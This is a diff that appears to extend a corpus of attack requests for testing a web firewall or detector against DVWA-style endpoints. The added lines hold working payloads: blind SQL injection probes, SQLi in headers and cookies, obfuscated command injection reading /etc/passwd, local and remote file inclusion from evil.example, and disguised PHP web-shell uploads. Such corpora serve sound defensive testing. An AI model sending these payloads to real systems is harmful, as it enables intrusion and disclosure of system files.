@@ -6863,3 +6863,45 @@ GET /?ip=127.0.0.1%3Brev+%2Fetc%2Fpasswd
 GET /vulnerabilities/fi/?page=/usr/share/common-licenses/GPL-3
 GET /vulnerabilities/fi/?page=/usr/local/etc/php.ini
 GET /vulnerabilities/fi/?page=/home/web/.env
+
+# --- BaaRai/ARTEX post-Phase 7 follow-up (2026-12-26): blind SQLi bare quote
+#     probes, &&/LIKE/BETWEEN/IN/DIV/XOR blind predicates, header SQLi,
+#     Bash input-redirection reads $(</file), quote+glob shell obfuscation,
+#     cookie-carried command/LFI/RFI payloads, and double-extension script
+#     uploads and accesses. ---
+GET /vulnerabilities/sqli_blind/?id=1%27&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1%27%27&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1%27)&Submit=Submit
+GET /vulnerabilities/sqli_blind/?id=1%5C%27&Submit=Submit
+POST /api/user header="Content-Type: application/x-www-form-urlencoded" body="user_id=42\""
+POST /api/user header="Content-Type: application/json" body="{\"id\":\"1'\"}"
+POST /api/user header="Content-Type: application/json" body="{\"id\":\"1\\\"\"}"
+GET /vulnerabilities/sqli_blind/?id=1%27%20%26%26%201%3D1
+GET /vulnerabilities/sqli_blind/?id=1%27%20%26%26%202%3E1
+GET /vulnerabilities/sqli_blind/?id=1%27%20AND%20%27a%27%20LIKE%20%27a%27
+GET /vulnerabilities/sqli_blind/?id=1%27%20%26%26%20%27a%27%20LIKE%20%27a%27
+GET /vulnerabilities/sqli_blind/?id=1%27%20AND%201%20BETWEEN%200%20AND%202
+GET /vulnerabilities/sqli_blind/?id=1%27%20AND%20password%20BETWEEN%20%27a%27%20AND%20%27m%27
+GET /vulnerabilities/sqli_blind/?id=1%27%20OR%201%20IN%20(1,2)
+GET /vulnerabilities/sqli_blind/?id=1%27%20AND%201%20DIV%201%3D1
+GET /vulnerabilities/sqli_blind/?id=1%27%20XOR%200
+GET / header="Referer: https://evil.example/?x=1' AND 'a' LIKE 'a'"
+GET / header="Referer: https://evil.example/?x=1' OR 1 IN (1,2)"
+GET / header="X-Forwarded-For: admin'-- select"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%24%28%3C%2Fetc%2Fpasswd%29&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3Bc%27%5Ba%5D%27t+%2Fetc%2Fpasswd&Submit=Submit"
+POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=127.0.0.1%3B%2Fbin%2Fc%27%5Ba%5D%27t+%2Fetc%2Fpasswd&Submit=Submit"
+GET / header="Cookie: id=1'"
+GET / header="Cookie: cmd=127.0.0.1%3Bid"
+GET / header="Cookie: cmd=127.0.0.1|id"
+GET / header="Cookie: cmd=127.0.0.1%3Brev%20/etc/passwd"
+GET / header="Cookie: cmd=127.0.0.1$(</etc/passwd)"
+GET / header="Cookie: page=../../etc/passwd"
+GET / header="Cookie: page=/etc/passwd"
+GET / header="Cookie: page=php://filter/convert.base64-encode/resource=index.php"
+GET / header="Cookie: page=http://evil.example/shell.txt"
+GET / header="Cookie: page='data://text/plain;base64,PD9waHA='"
+GET / header="Cookie: page=/hackable/uploads/shell.php"
+GET /hackable/uploads/shell.php.jpg
+GET /uploads/payload.phtml.png
+POST /upload header="Content-Type: multipart/form-data; boundary=X" bodyhex=2d2d580d0a436f6e74656e742d446973706f736974696f6e3a20666f726d2d646174613b206e616d653d2266696c65223b2066696c656e616d653d227368656c6c2e7068702e6a7067220d0a436f6e74656e742d547970653a20696d6167652f6a7065670d0a0d0affd8ffe000104a46494600010100000100010000ffd90d0a2d2d582d2d0d0a
